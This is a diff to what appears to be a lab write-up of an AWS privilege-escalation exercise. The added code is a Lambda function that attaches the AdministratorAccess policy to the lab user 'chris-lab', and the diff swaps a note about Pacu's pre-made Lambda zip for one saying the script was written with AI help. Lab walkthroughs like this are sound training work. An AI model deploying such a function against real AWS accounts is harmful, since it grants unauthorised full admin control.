@@ -254,18 +254,24 @@ But now looking at the attached policy for this new role i assumed i see it has 
 # Full admin access
 
 ```python
+❯❯❯ cat > lambda_function.py << 'EOF'
+import boto3
 
+def lambda_handler(event, context):
+    username = "chris-lab"
+    admin_policy_arn = "arn:aws:iam::aws:policy/AdministratorAccess"
+    iam = boto3.client('iam')
+    try:
+        iam.attach_user_policy(UserName=username, PolicyArn=admin_policy_arn)
+        print(f"Successfully attached AdministratorAccess to user {username}")
+    except Exception as e:
+        print(f"Error attaching policy: {str(e)}")
+EOF
 ```
 
-Ill use the pre made lambda zip in pacu to exploit this rather than making my own
+First ill create the python script with the help of AI
 
-Ill ensure to specify the `cg-debug-role-lab` role and the current creds
 
-```python
-
-```
-
-Then ill just invoke the new function
 
 
 
